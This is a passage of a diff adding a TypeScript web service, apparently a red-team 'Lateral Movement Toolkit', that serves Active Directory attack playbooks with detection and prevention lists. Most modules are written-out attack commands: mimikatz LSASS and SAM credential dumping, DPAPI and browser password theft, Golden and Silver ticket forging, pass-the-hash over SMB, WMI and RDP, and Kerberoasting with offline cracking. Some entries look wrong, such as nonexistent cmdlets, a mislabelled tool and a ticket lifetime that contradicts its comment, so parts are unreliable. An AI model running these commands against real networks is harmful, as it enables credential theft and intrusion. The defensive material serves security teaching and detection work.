@@ -1,0 +1,1941 @@
+     1→/**
+     2→ * Lateral Movement Toolkit - Enterprise Security Simulation Service
+     3→ * 
+     4→ * ⚠️ AUTHORIZED USE ONLY ⚠️
+     5→ * This toolkit is designed for authorized red team exercises, 
+     6→ * penetration testing, and security education purposes only.
+     7→ * 
+     8→ * Port: 3066
+     9→ */
+    10→
+    11→import { Hono } from 'hono';
+    12→import { cors } from 'hono/cors';
+    13→import { serve } from '@hono/node-server';
+    14→
+    15→const app = new Hono();
+    16→app.use('*', cors());
+    17→
+    18→// ============================================================================
+    19→// TYPE DEFINITIONS
+    20→// ============================================================================
+    21→
+    22→interface AttackStep {
+    23→  step: number;
+    24→  name: string;
+    25→  description: string;
+    26→  commands?: string[];
+    27→  tools?: string[];
+    28→  indicators?: string[];
+    29→}
+    30→
+    31→interface AttackResponse {
+    32→  technique: string;
+    33→  mitreId: string[];
+    34→  severity: 'critical' | 'high' | 'medium' | 'low';
+    35→  description: string;
+    36→  prerequisites: string[];
+    37→  steps: AttackStep[];
+    38→  detectionSignatures: string[];
+    39→  preventionRecommendations: string[];
+    40→  references: string[];
+    41→}
+    42→
+    43→interface FullChainStep {
+    44→  phase: string;
+    45→  technique: string;
+    46→  target: string;
+    47→  description: string;
+    48→  command: string;
+    49→  mitreId: string;
+    50→}
+    51→
+    52→// ============================================================================
+    53→// PASS-THE-HASH (PtH) MODULE
+    54→// ============================================================================
+    55→
+    56→function generatePassTheHashResponse(targetInfo: any): AttackResponse {
+    57→  return {
+    58→    technique: "Pass-the-Hash (PtH)",
+    59→    mitreId: ["T1550.002", "T1110.002"],
+    60→    severity: "critical",
+    61→    description: "Pass-the-Hash is an attack technique that allows authentication to remote systems using the NTLM hash of a user's password instead of requiring the actual plaintext password. This technique exploits how NTLM authentication works.",
+    62→    prerequisites: [
+    63→      "Local Administrator access on compromised host",
+    64→      "Valid NTLM hash (can extract from memory, SAM database, or NTDS.dit)",
+    65→      "Network connectivity to target system",
+    66→      "SMB/RDP service accessible on target"
+    67→    ],
+    68→    steps: [
+    69→      {
+    70→        step: 1,
+    71→        name: "NTLM Hash Extraction",
+    72→        description: "Extract NTLM hashes from compromised system using various methods",
+    73→        commands: [
+    74→          "# Using mimikatz for in-memory hash extraction",
+    75→          "privilege::debug",
+    76→          "sekurlsa::logonpasswords",
+    77→          "",
+    78→          "# Alternative: Dump LSASS with procdump",
+    79→          "procdump64 -ma lsass.exe lsass.dmp",
+    80→          "",
+    81→          "# Then extract offline",
+    82→          "mimikatz # sekurlsa::minidump lsass.dmp",
+    83→          "mimikatz # sekurlsa::logonpasswords"
+    84→        ],
+    85→        tools: ["mimikatz", "procdump", "tasklist", "psexec"],
+    86→        indicators: [
+    87→          "LSASS process dump creation (Event ID 10)",
+    88→          "Suspicious handle access to LSASS",
+    89→          "mimikatz execution signatures"
+    90→        ]
+    91→      },
+    92→      {
+    93→        step: 2,
+    94→        name: "Overpass-the-Hash (Key Exchange)",
+    95→        description: "Convert NTLM hash to Kerberos Ticket Granting Ticket (TGT) for more flexible lateral movement options",
+    96→        commands: [
+    97→          "# Overpass-the-Hash with mimikatz",
+    98→          "sekurlsa::pth /user:admin /domain:corp.local /ntlm:AAD3B435B51404EEAAD3B435B51404EE:hash /run:powershell.exe",
+    99→          "",
+   100→          "# Using Rubeus for Kerberos-based PtH",
+   101→          "Rubeus.exe asktgt /domain:corp.local /user:admin /rc4:ntlmhash /ptt",
+   102→          "",
+   103→          "# With specific encryption type",
+   104→          "Rubeus.exe asktgt /domain:corp.local /user:admin /aes256:aeskey /ptt"
+   105→        ],
+   106→        tools: ["mimikatz", "Rubeus", "kekeo"],
+   107→        indicators: [
+   108→          "Kerberos TGT request with RC4 encryption (unusual)",
+   109→          "Unexpected TGT issuance pattern",
+   110→          "Logon type 9 or 11 events from unusual sources"
+   111→        ]
+   112→      },
+   113→      {
+   114→        step: 3,
+   115→        name: "PtH via WMI/WinRM",
+   116→        description: "Use extracted hash to execute commands remotely via Windows Management Instrumentation",
+   117→        commands: [
+   118→          "# Using pth-wmis with Impacket",
+   119→          "pth-wmis -hashes :aad3b435b51404eeaad3b435b51404ee:hash admin@target",
+   120→          "",
+   121→          "# PowerShell with PtH credential object",
+   122→          "$cred = New-Object System.Management.Automation.PSCredential('admin', (ConvertTo-SecureString 'hash' -AsPlainText -Force))",
+   123→          "Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList 'cmd.exe' -ComputerName target -Credential $cred",
+   124→          "",
+   125→          "# Evil-WinRM with hash",
+   126→          "evil-winrm -i target -u admin -H hash"
+   127→        ],
+   128→        tools: ["Impacket", "Evil-WinRM", "PowerShell", " CrackMapExec"],
+   129→        indicators: [
+   130→          "WMI process creation events (Event ID 5861)",
+   131→          "WinRM connection without initial plaintext auth",
+   132→          "Remote PowerShell session from non-admin workstation"
+   133→        ]
+   134→      },
+   135→      {
+   136→        step: 4,
+   137→        name: "PtH via SMB",
+   138→        description: "Authenticate to SMB shares and execute payloads using pass-the-hash",
+   139→        commands: [
+   140→          "# Using pth-smbclient (Impacket)",
+   141→          "pth-smbclient //target/admin$ -U admin --pw-nt-hash hash",
+   142→          "",
+   143→          "# PsExec style execution with hash",
+   144→          "psexec.py -hashes :ntlmhash domain/admin@target",
+   145→          "",
+   146→          "# wmiexec.py with hash",
+   147→          "wmiexec.py -hashes :ntlmhash domain/admin@target",
+   148→          "",
+   149→          "# atexec.py scheduled task execution",
+   150→          "atexec.py -hashes :ntlmhash domain/admin@target 'whoami'"
+   151→        ],
+   152→        tools: ["Impacket suite", "PsExec", "smbclient", "CrackMapExec"],
+   153→        indicators: [
+   154→          "SMB session authentication events (Event ID 4624 Type 3)",
+   155→          "Admin$ share access from unusual systems",
+   156→          "Multiple failed authentications followed by success"
+   157→        ]
+   158→      },
+   159→      {
+   160→        step: 5,
+   161→        name: "PtH via RDP",
+   162→        description: "Establish Remote Desktop sessions using NTLM hash authentication",
+   163→        commands: [
+   164→          "# RestrictedAdmin mode RDP (disables NLA at target)",
+   165→          "/restrictedAdmin flag in mstsc",
+   166→          "",
+   167→          "# First inject hash into session",
+   168→          "sekurlsa::pth /user:admin /domain:corp.local /ntlm:hash /restrictedadmin /run:mstsc.exe /v:target",
+   169→          "",
+   170→          "# Or use xfreerdp with restricted admin mode",
+   171→          "xfreerdp /v:target /u:admin /pth:hash +restricted-admin"
+   172→        ],
+   173→        tools: ["mstsc", "xfreerdp", "mimikatz", "rdesktop"],
+   174→        indicators: [
+   175→          "Restricted Admin mode RDP connections (Event ID 21)",
+   176→          "NLA bypass attempts",
+   177→          "RDP logon from unexpected source IPs"
+   178→        ]
+   179→      }
+   180→    ],
+   181→    detectionSignatures: [
+   182→      "Event ID 4624: Logon with explicit credentials (Logon Type 2, 3, 9, 10)",
+   183→      "Event ID 4648: Logon attempt using explicit credentials",
+   184→      "LSASS memory access by non-system processes",
+   185→      "Creation of LSASS dump files (%temp% or %windir%\\temp)",
+   186→      "Authentication using NTLM when Kerberos should be available",
+   187→      "Multiple authentication failures followed by immediate success",
+   188→      "Unusual process parent-child relationships (cmd → powershell → wmic)",
+   189→      "Security package negotiation including NTLM only (no Kerberos)",
+   190→      "Registry key creation: HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\RestrictedAdmin",
+   191→      "Network connections to port 445 (SMB) or 3389 (RDP) after hash extraction"
+   192→    ],
+   193→    preventionRecommendations: [
+   194→      "Enable Protected Users security group (disables NTLM for members)",
+   195→      "Implement LSA Protection (RunAsPPL) to prevent code injection into LSASS",
+   196→      "Enable Windows Defender Credential Guard (isolates secrets in VBS)",
+   197→      "Configure 'Network security: Restrict NTLM: Outgoing NTLM traffic to remote servers' to 'Deny all'",
+   198→      "Enable SMB Signing to prevent relay attacks",
+   199→      "Disable WMI and WinRM if not required, restrict to specific admins",
+   200→      "Implement Privileged Access Workstations (PAWs) for admin accounts",
+   201→      "Monitor and alert on LSASS access attempts",
+   202→      "Deploy ATA/ATP solutions for behavioral analysis",
+   203→      "Require smart card or FIDO2 for privileged account authentication",
+   204→      "Enable Extended Protection for Authentication where possible",
+   205→      "Segment networks to limit lateral movement paths"
+   206→    ],
+   207→    references: [
+   208→      "https://attack.mitre.org/techniques/T1550/002/",
+   209→      "https://docs.microsoft.com/en-us/security-updates/SecurityAdvisories/2014/2871997",
+   210→      "https://www.sans.org/whitepapers/36535/",
+   211→      "https://blog.xpnsec.com/overpass-the-hash/"
+   212→    ]
+   213→  };
+   214→}
+   215→
+   216→// ============================================================================
+   217→// PASS-THE-TICKET (PtT) MODULE
+   218→// ============================================================================
+   219→
+   220→function generatePassTheTicketResponse(targetInfo: any): AttackResponse {
+   221→  return {
+   222→    technique: "Pass-the-Ticket (PtT)",
+   223→    mitreId: ["T1550.003", "T1558.001"],
+   224→    severity: "critical",
+   225→    description: "Pass-the-Ticket involves extracting Kerberos tickets from memory or creating forged tickets (Golden/Silver Tickets) to authenticate to services without knowing the user's password.",
+   226→    prerequisites: [
+   227→      "Local Administrator access on compromised host",
+   228→      "Access to ticket cache (memory or file system)",
+   229→      "For Golden Tickets: KRBTGT hash (requires Domain Admin or equivalent)",
+   230→      "For Silver Tickets: Service account hash"
+   231→    ],
+   232→    steps: [
+   233→      {
+   234→        step: 1,
+   235→        name: "Kerberos Ticket Extraction",
+   236→        description: "Extract valid TGT and TGS tickets from current session memory",
+   237→        commands: [
+   238→          "# List all cached tickets",
+   239→          "klist",
+   240→          "",
+   241→          "# Extract tickets with mimikatz",
+   242→          "privilege::debug",
+   243→          "kerberos::list /export",
+   244→          "",
+   245→          "# Export specific ticket format",
+   246→          "kerberos::list /export .\\tickets\\"
+   247→        ],
+   248→        tools: ["mimikatz", "klist", "Rubeus", "Kekeo"],
+   249→        indicators: [
+   250→          "Ticket export operations in security logs",
+   251→          "Access to Kerberos ticket cache files"
+   252→        ]
+   253→      },
+   254→      {
+   255→        step: 2,
+   256→        name: "Golden Ticket Generation",
+   257→        description: "Create forged TGT signed with KRBTGT hash for any user with arbitrary privileges",
+   258→        commands: [
+   259→          "# Extract KRBTGT hash (requires DA equivalent)",
+   260→          "lsadump::dcsync /domain:corp.local /user:krbtgt",
+   261→          "",
+   262→          "# Generate Golden Ticket - 10 year validity",
+   263→          "kerberos::golden /user:admin /domain:corp.local /sid:S-1-5-21-x /krbtgt:hash /groups:512 /id:500 /startoffset:-0 /endin:600 /renewmax:10080 /ptt",
+   264→          "",
+   265→          "# Golden Ticket with Rubeus",
+   266→          "Rubeus.exe golden /rc4:krbtgt_hash /user:admin /domain:corp.local /sid:domain-sid /groups:502,512,518,519,520 /ptt"
+   267→        ],
+   268→        tools: ["mimikatz", "Rubeus", "Kekeo"],
+   269→        indicators: [
+   270→          "TGT issued with lifetime > 10 hours (default max)",
+   271→          "TGT issued outside of KDC normal operations",
+   272→          "Unusual service ticket requests for sensitive resources"
+   273→        ]
+   274→      },
+   275→      {
+   276→        step: 3,
+   277→        name: "Silver Ticket Creation",
+   278→        description: "Create forged TGS tickets for specific services without contacting KDC",
+   279→        commands: [
+   280→          "# Silver Ticket for CIFS (file share access)",
+   281→          "kerberos::silver /service:CIFS/dc01.corp.local /domain:corp.local /sid:S-1-5-21-x /aes256:computer_hash /user:admin /groups:512 /startoffset:-0 /endin:600 /renewmax:10080 /ptt",
+   282→          "",
+   283→          "# Silver Ticket for HOST service (PSExec/WMI)",
+   284→          "kerberos::silver /service:HOST/dc01.corp.local /domain:corp.local /sid:domain-sid /rc4:computer_hash /user:admin /ptt",
+   285→          "",
+   286→          "# Silver Ticket for LDAP (DCSync)",
+   287→          "kerberos::silver /service:LDAP/dc01.corp.local /domain:corp.local /sid:domain-sid /aes256:dc_hash /user:admin /groups:512 /ptt"
+   288→        ],
+   289→        tools: ["mimikatz", "Rubeus"],
+   290→        indicators: [
+   291→          "Service tickets without corresponding TGT issuance",
+   292→          "Tickets for sensitive services (LDAP, CIFS, HOST) from unusual accounts",
+   293→          "Pre-authentication skipped for service tickets"
+   294→        ]
+   295→      },
+   296→      {
+   297→        step: 4,
+   298→        name: "TGT/TGS Manipulation",
+   299→        description: "Modify existing tickets or inject forged tickets into current session",
+   300→        commands: [
+   301→          "# Inject ticket into current session",
+   302→          "kerberos::ptt ticket.kirbi",
+   303→          "",
+   304→          "# Inject with Rubeus",
+   305→          "Rubeus.exe ptt /ticket:ticket.kirbi",
+   306→          "",
+   307→          "# Convert ccache to kirbi format",
+   308→          "Rubeus.exe convert /ccache:tickets.ccache"
+   309→        ],
+   310→        tools: ["mimikatz", "Rubeus"],
+   311→        indicators: [
+   312→          "Ticket injection events",
+   313→          "Session ticket modifications"
+   314→        ]
+   315→      },
+   316→      {
+   317→        step: 5,
+   318→        name: "Ticket Reuse Across Sessions",
+   319→        description: "Export and reuse tickets on different machines for persistence",
+   320→        commands: [
+   321→          "# Export all tickets to files",
+   322→          "Rubeus.exe dump /service:user /outfile:tickets",
+   323→          "",
+   324→          "# Later import on new machine",
+   325→          "Rubeus.exe pti /ticket:ticket.kirbi",
+   326→          "",
+   327→          "# Or use base64 encoded ticket",
+   328→          "Rubeus.exe ptt /ticket:doIFljCC..."
+   329→        ],
+   330→        tools: ["Rubeus", "mimikatz"],
+   331→        indicators: [
+   332→          "Same ticket used across multiple source IPs",
+   333→          "Ticket reuse after original session ended"
+   334→        ]
+   335→      }
+   336→    ],
+   337→    detectionSignatures: [
+   338→      "Event ID 4769: Kerberos Service Ticket Request - check for missing pre-auth",
+   339→      "Event ID 4768: Kerberos TGT Request - monitor for unusual patterns",
+   340→      "Event ID 4769 with Failure Code 0x19 (pre-authentication failed then success)",
+   341→      "TGT tickets with lifetime exceeding MaxTicketAge policy (default 10 hours)",
+   342→      "KRBTGT account password change detection (indicates compromise investigation)",
+   343→      "Service tickets requested without prior TGT request (Silver Ticket indicator)",
+   344→      "Tickets encrypted with weak encryption types (RC4 when AES expected)",
+   345→      "Unusual ticket options (name_canonicalize, ok_as_delegate, etc.)",
+   346→      "DCSync replication requests (Event ID 4662)",
+   347→      "Audit entries for DRSR protocol usage"
+   348→    ],
+   349→    preventionRecommendations: [
+   350→      "Change KRBTGT password twice (to invalidate existing Golden Tickets)",
+   351→      "Enable 'Protect users against Kerberos Golden Ticket attacks' GPO (if available)",
+   352→      "Implement Microsoft's Enhanced Security Admin ESA) model",
+   353→      "Enable Kerberos Event Logging for detailed ticket analysis",
+   354→      "Deploy Advanced Audit Policy for Account Management",
+   355→      "Monitor for DCSync attacks (protect Replication-Get-Changes-All right)",
+   356→      "Use Privileged Access Workstations (PAWs) for Tier 0 accounts",
+   357→      "Implement Just-In-Time (JIT) access for privileged accounts",
+   358→      "Enable SID Filter on external trusts",
+   359→      "Deploy real-time SIEM correlation for Kerberos anomalies",
+   360→      "Consider implementing RFC 8009 (AES-SHA2) for stronger ticket encryption"
+   361→    ],
+   362→    references: [
+   363→      "https://attack.mitre.org/techniques/T1550/003/",
+   364→      "https://adsecurity.org/?p=2015",
+   365→      "https://github.com/GhostPack/Rubeus",
+   366→      "https://shenaniganslabs.io/2019/01/28/War-Quieting.html"
+   367→    ]
+   368→  };
+   369→}
+   370→
+   371→// ============================================================================
+   372→// KERBEROASTING MODULE
+   373→// ============================================================================
+   374→
+   375→function generateKerberoastResponse(targetInfo: any): AttackResponse {
+   376→  return {
+   377→    technique: "Kerberoasting & AS-REP Roasting",
+   378→    mitreId: ["T1558.003", "T1558.001"],
+   379→    severity: "high",
+   380→    description: "Kerberoasting exploits the fact that any domain user can request Kerberos service tickets for accounts with SPNs. These tickets are encrypted with the service account's password, allowing offline cracking.",
+   381→    prerequisites: [
+   382→      "Valid domain account (any user can request SPN tickets)",
+   383→      "Network connectivity to Domain Controller",
+   384→      "Wordlist for offline cracking (rockyou.txt, custom lists)"
+   385→    ],
+   386→    steps: [
+   387→      {
+   388→        step: 1,
+   389→        name: "SPN Enumeration",
+   390→        description: "Find service accounts with associated Service Principal Names (SPNs)",
+   391→        commands: [
+   392→          "# Using setspn (native Windows tool)",
+   393→          "setspn -q */*",
+   394→          "setspn -T corp.local -F /*",
+   395→          "",
+   396→          "# Using PowerShell ActiveDirectory module",
+   397→          "Get-ADUser -Filter {ServicePrincipalName -like '*'} -Properties ServicePrincipalName | Select Name, ServicePrincipalName",
+   398→          "",
+   399→          "# Using PowerView (PowerShell)",
+   400→          "Get-DomainUser -SPN | Select Name, SamAccountName, ServicePrincipalName",
+   401→          "",
+   402→          "# BloodHound data collection",
+   403→          "SharpHound.exe --CollectionMethods Session,LoggedOn,SPNTargets"
+   404→        ],
+   405→        tools: ["setspn", "PowerView", "BloodHound", "ActiveDirectory module", "ldapsearch"],
+   406→        indicators: [
+   407→          "Large number of SPN queries in short time",
+   408→          "Anonymous or low-privilege account querying SPNs extensively"
+   409→        ]
+   410→      },
+   411→      {
+   412→        step: 2,
+   413→        name: "TGS Request (Kerberoastable Accounts)",
+   414→        description: "Request service tickets for identified SPN accounts with crackable encryption",
+   415→        commands: [
+   416→          "# Request TGS with RC4 (weakest, easiest to crack)",
+   417→          "Add-KerberosTicket -Password 'YourPass' -OutputFormat JtR",
+   418→          "",
+   419→          "# Using Rubeus for Kerberoasting",
+   420→          "Rubeus.exe kerberoast /outfile:kerberoast_hashes.txt /rc4opsec",
+   421→          "",
+   422→          "# Request specific SPN ticket",
+   423→          "Rubeus.exe kerberoast /user:sqlservice /simple",
+   424→          "",
+   425→          "# Using Impacket",
+   426→          " GetUserSPNs.py -request -dc-ip dc01 corp.local/user:pass -outputfile hashes.txt",
+   427→          "",
+   428→          "# Request ticket with specific encryption",
+   429→          "Rubeus.exe kerberoast /tgtdeleg /aes256"
+   430→        ],
+   431→        tools: ["Rubeus", "Impacket", "Invoke-Kerberoast", "ASREPRoast"],
+   432→        indicators: [
+   433→          "Event ID 4769: Service ticket requests for multiple SPNs",
+   434→          "Requests specifying RC4_HMAC_NT encryption type",
+   435→          "Single account requesting many different SPN tickets"
+   436→        ]
+   437→      },
+   438→      {
+   439→        step: 3,
+   440→        name: "AS-REP Roasting",
+   441→        description: "Target accounts with 'Do not require Kerberos preauthentication' enabled",
+   442→        commands: [
+   443→          "# Find AS-REP roastable accounts",
+   444→          "Get-DomainUser -PreAuthNotRequired | Select Name",
+   445→          "",
+   446→          "# Using ldapsearch",
+   447→          "ldapsearch -x -H ldap://dc01 -D '' -w '' -b \"dc=corp,dc=local\" \"(&(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))\" sAMAccountName",
+   448→          "",
+   449→          "# Request AS-REP (no preauth = encrypted with user password)",
+   450→          "Rubeus.exe asreproast /outfile:asrep_hashes.txt /format:hashcat",
+   451→          "",
+   452→          "# Using Impacket",
+   453→          "GetNPUsers.py -dc-ip dc01 corp.local/ -no-pass -outputfile asrep.txt"
+   454→        ],
+   455→        tools: ["Rubeus", "Impacket", "PowerView", "ldapsearch"],
+   456→        indicators: [
+   457→          "Event ID 4768: TGT requests without pre-authentication",
+   458→          "Queries targeting userAccountControl attribute"
+   459→        ]
+   460→      },
+   461→      {
+   462→        step: 4,
+   463→        name: "Offline Cracking",
+   464→        description: "Crack captured ticket hashes offline using GPU/CPU crackers",
+   465→        commands: [
+   466→          "# Hashcat mode 13100 (Kerberos TGS-REP)",
+   467→          "hashcat -m 13100 -a 0 kerberoast_hashes.txt wordlist.txt",
+   468→          "",
+   469→          "# Hashcat mode 18200 (AS-REP)",
+   470→          "hashcat -m 18200 -a 0 asrep_hashes.txt wordlist.txt",
+   471→          "",
+   472→          "# John the Ripper format",
+   473→          "john --wordlist=wordlist.txt kerberoast_hashes.txt",
+   474→          "",
+   475→          "# Targeted cracking with rules",
+   476→          "hashcat -m 13100 hashes.txt rockyou.txt -r best64.rule"
+   477→        ],
+   478→        tools: ["hashcat", "John the Ripper", "GPU hardware"],
+   479→        indicators: [
+   480→          "N/A - Offline activity, no network signatures"
+   481→        ]
+   482→      },
+   483→      {
+   484→        step: 5,
+   485→        name: "Post-Exploitation",
+   486→        description: "Utilize cracked credentials for privilege escalation and lateral movement",
+   487→        commands: [
+   488→          "# Authenticate with cracked password",
+   489→          "runas /netonly /user:corp\\sqlservice cmd.exe",
+   490→          "",
+   491→          "# Use cracked creds for DCSync if DA",
+   492→          "mimikatz # lsadump::dcsync /domain:corp.local /user:administrator",
+   493→          "",
+   494→          "# Check group membership",
+   495→          "net user /domain sqlservice",
+   496→          "",
+   497→          "# If service account has admin rights",
+   498→          "psexec.py corp.local/sqlservice:crackedpass@dc01"
+   499→        ],
+   500→        tools: ["mimikatz", "Impacket", "PowerShell", "CrackMapExec"],
+   501→        indicators: [
+   502→          "Service account authentication from unusual workstations",
+   503→          "Privilege escalation patterns following Kerberoasting timeline"
+   504→        ]
+   505→      }
+   506→    ],
+   507→    detectionSignatures: [
+   508→      "Event ID 4769: Monitor for RC4 encryption type in ticket requests",
+   509→      "Event ID 4768: TGT requests without pre-authentication (Failure Code 0x6)",
+   510→      "Pattern: Single account requesting tickets for many different SPNs within minutes",
+   511→      "UserAccountControl attribute enumeration (checking for 4194304 flag)",
+   512→      "Service account passwords that haven't changed in > 1 year",
+   513→      "Unusual tool execution: PowerShell with specific Kerberos .NET classes",
+   514→      "LDAP queries filtering on servicePrincipalName attribute",
+   515→      "Successive 4769 events for accounts not normally accessed by user"
+   516→    ],
+   517→    preventionRecommendations: [
+   518→      "Enforce strong, complex passwords for service accounts (25+ characters)",
+   519→      "Rotate service account passwords regularly (automate where possible)",
+   520→      "Use Group Managed Service Accounts (gMSA) for automatic password management",
+   521→      "Disable RC4 encryption: 'Support RC4 for Kerberos' = Disabled (risk assessment needed)",
+   522→      "Ensure 'Do not require Kerberos preauthentication' is disabled for all accounts",
+   523→      "Implement Privileged Access Workstations (PAWs)",
+   524→      "Monitor and alert on SPN enumeration activities",
+   525→      "Deploy honeypot SPN accounts with alerts on ticket requests",
+   526→      "Restrict which accounts can register SPNs",
+   527→      "Use Azure AD / Entra ID where Kerberoasting doesn't apply"
+   528→    ],
+   529→    references: [
+   530→      "https://attack.mitre.org/techniques/T1558/003/",
+   531→      "https://blog.stealthbits.com/kerberoasting-complete-guide/",
+   532→      "https://github.com/GhostPack/Rubeus",
+   533→      "https://www.harmj0y.net/blog/activedirectory/kerberoasting-revisited/"
+   534→    ]
+   535→  };
+   536→}
+   537→
+   538→// ============================================================================
+   539→// CREDENTIAL DUMPING MODULE
+   540→// ============================================================================
+   541→
+   542→function generateCredentialDumpResponse(targetInfo: any): AttackResponse {
+   543→  return {
+   544→    technique: "Credential Dumping",
+   545→    mitreId: ["T1003.001", "T1003.002", "T1003.004", "T1003.005", "T1003.007"],
+   546→    severity: "critical",
+   547→    description: "Credential dumping involves extracting authentication material (passwords, hashes, tokens, keys) from the operating system, memory, or application storage.",
+   548→    prerequisites: [
+   549→      "SYSTEM-level privileges for most techniques",
+   550→      "Local Administrator access minimum",
+   551→      "Ability to execute code on target",
+   552→      "Debug/SeDebugPrivilege for memory dumping"
+   553→    ],
+   554→    steps: [
+   555→      {
+   556→        step: 1,
+   557→        name: "LSASS Memory Dumping",
+   558→        description: "Extract credentials from Local Security Authority Subsystem Service memory",
+   559→        commands: [
+   560→          "# Method 1: Task Manager (GUI - creates minidump)",
+   561→          "# Go to Details tab -> Right-click lsass.exe -> Create dump file",
+   562→          "",
+   563→          "# Method 2: Procdump (Sysinternals - may be detected)",
+   564→          "procdump64 -ma lsass.exe C:\\temp\\lsass.dmp",
+   565→          "",
+   566→          "# Method 3: comsvcs.dll (LOLBins - less detection)",
+   567→          "rundll32 C:\\windows\\system32\\comsvcs.dll, MiniDump <PID> C:\\temp\\lsass.dmp full",
+   568→          "",
+   569→          "# Method 4: Direct memory read with mimikatz",
+   570→          "mimikatz # privilege::debug",
+   571→          "mimikatz # sekurlsa::logonpasswords",
+   572→          "",
+   573→          "# Method 5: NanoDump (reflective, AV evasion)",
+   574→          "NanoDump --write C:\\temp\\lsass.dmp",
+   575→          "",
+   576→          "# Analyze offline",
+   577→          "mimikatz # sekurlsa::minidump lsass.dmp",
+   578→          "mimikatz # sekurlsa::logonpasswords"
+   579→        ],
+   580→        tools: ["mimikatz", "procdump", "NanoDump", "Out-MiniDump", "comsvcs.dll"],
+   581→        indicators: [
+   582→          "Event ID 10: Process Access (lsass.exe handle acquisition)",
+   583→          "Handle granted with PROCESS_VM_READ access",
+   584→          "Creation of dump files in temp directories",
+   585→          "Suspicious child processes of lsass.exe"
+   586→        ]
+   587→      },
+   588→      {
+   589→        step: 2,
+   590→        name: "SAM Database Extraction",
+   591→        description: "Extract local account hashes from Security Account Manager database",
+   592→        commands: [
+   593→          "# Method 1: Registry export (requires SYSTEM)",
+   594→          "reg save HKLM\\SAM sam.backup",
+   595→          "reg save HKLM\\SYSTEM system.backup",
+   596→          "reg save HKLM\\SECURITY sec.backup",
+   597→          "",
+   598→          "# Method 2: mimikatz SAM dump",
+   599→          "mimikatz # lsadump::sam",
+   600→          "",
+   601→          "# Method 3: SecretsDump.py (Impacket)",
+   602→          "secretsdump.py -sam sam.backup -system system.backup LOCAL",
+   603→          "",
+   604→          "# Method 4: Live extraction",
+   605→          "secretsdump.py ADMINISTRATOR:@target"
+   606→        ],
+   607→        tools: ["mimikatz", "Impacket", "reg", "pwdump", "fgdump"],
+   608→        indicators: [
+   609→          "Registry hive exports (SAM, SYSTEM, SECURITY)",
+   610→          "Access to protected registry keys",
+   611→          "Backup operator account usage"
+   612→        ]
+   613→      },
+   614→      {
+   615→        step: 3,
+   616→        name: "Cached Credentials Retrieval",
+   617→        description: "Retrieve domain credentials cached for offline logons",
+   618→        commands: [
+   619→          "# List cached entries",
+   620→          "mimikatz # lsadump::cache",
+   621→          "",
+   622→          "# Dump cached domain credentials",
+   623→          "reg save HKLM\\SECURITY security.save",
+   624→          "mimikatz # lsadump::cache",
+   625→          "",
+   626→          "# With specific format",
+   627→          "mimikatz # sekurlsa::cachedcredentials"
+   628→        ],
+   629→        tools: ["mimikatz", "Cachedump", "Creddump"],
+   630→        indicators: [
+   631→          "Registry access to SECURITY hive",
+   632→          "Cached logon information queries"
+   633→        ]
+   634→      },
+   635→      {
+   636→        step: 4,
+   637→        name: "DPAPI Master Key Extraction",
+   638→        description: "Extract Data Protection API master keys for decrypting stored secrets",
+   639→        commands: [
+   640→          "# List DPAPI master keys",
+   641→          "mimikatz # crypto::system /save:C:\\keys\\",
+   642→          "",
+   643→          "# Decrypt DPAPI protected blob",
+   644→          "mimikatz # dpapi::masterkey /in:\"C:\\Users\\user\\AppData\\Roaming\\Microsoft\\Protect\\SID\\key\" /rpc",
+   645→          "",
+   646→          "# Decrypt credential files",
+   647→          "mimikatz # dpapi::cred /in:\"C:\\Users\\user\\AppData\\Local\\Microsoft\\Credentials\\cred_file\"",
+   648→          "",
+   649→          "# Chrome cookie decryption",
+   650→          "mimikatz # dpapi::chrome /in:\"%localappdata%\\google\\chrome\\userdata\\default\\cookies\""
+   651→        ],
+   652→        tools: ["mimikatz", "DPAPImk", "Credman"],
+   653→        indicators: [
+   654→          "DPAPI master key access attempts",
+   655→          "Unusual CryptoAPI calls",
+   656→          "Access to user profile protection folders"
+   657→        ]
+   658→      },
+   659→      {
+   660→        step: 5,
+   661→        name: "Browser Credential Theft",
+   662→        description: "Extract saved passwords, cookies, and sessions from browsers",
+   663→        commands: [
+   664→          "# Chrome credential extraction",
+   665→          "# Location: %localappdata%\\google\\chrome\\userdata\\default\\Login Data",
+   666→          "# Requires DPAPI decryption of 'encrypted_key' column",
+   667→          "",
+   668→          "# Using SharpChrome (C#)",
+   669→          "SharpChrome.exe logins /command",
+   670→          "",
+   671→          "# Using Invoke-ChromeDump (PowerShell)",
+   672→          "Invoke-ChromeDump -OutputFile chrome_creds.txt",
+   673→          "",
+   674→          "# Firefox credential extraction",
+   675→          "# Location: %appdata%\\mozilla\\firefox\\profiles\\*.profile\\logins.json",
+   676→          "# Requires key4.db/NSSKey decryption",
+   677→          "",
+   678→          "# Using FireFox-Dump",
+   679→          "FireFox-Dump.exe"
+   680→        ],
+   681→        tools: ["SharpChrome", "Invoke-ChromeDump", "LaZagne", "WireLurker", "HackBrowserData"],
+   682→        indicators: [
+   683→          "Access to browser credential databases",
+   684→          "SQLite database access for Login Data files",
+   685→          "DPAPI calls from non-browser processes"
+   686→        ]
+   687→      }
+   688→    ],
+   689→    detectionSignatures: [
+   690→      "Event ID 10: Kernel detects handle to LSASS with suspicious access mask",
+   691→      "Event ID 4656: Handle requested to LSASS object",
+   692→      "Antivirus detections for known credential dumping tools",
+   693→      "LSASS protection registry modification attempts",
+   694→      "Creation of mini-dump files matching LSASS PID",
+   695→      "Command line containing 'sekurlsa', 'logonpasswords', 'MiniDump'",
+   696→      "PowerShell AMSI alerts for credential access cmdlets",
+   697→      "Suspicious DLL loads by utility processes (comsvcs, taskhostw)",
+   698→      "WMI event subscription for process creation monitoring",
+   699→      "EDR telemetry: Unusual memory read patterns targeting LSASS"
+   700→    ],
+   701→    preventionRecommendations: [
+   702→      "Enable Windows Defender LSA Protection (RunAsPPL) - REQUIRES REBOOT",
+   703→      "Enable Windows Defender Credential Guard (Virtualization-Based Security)",
+   704→      "Implement Attack Surface Reduction (ASR) rules for credential theft",
+   705→      "Block credential dumping tools via AppLocker/WDAC",
+   706→      "Enable Event logging for Process Creation (command line logging)",
+   707→      "Deploy EDR solution with LSASS access monitoring",
+   708→      "Remove unnecessary administrator accounts",
+   709→      "Limit CachedLogonsCount registry value (default 10, reduce to 0-2)",
+   710→      "Enable BitLocker with TPM to protect DPAPI at rest",
+   711→      "Implement browser policies to disable password saving",
+   712→      "Use centralized password managers instead of browser storage",
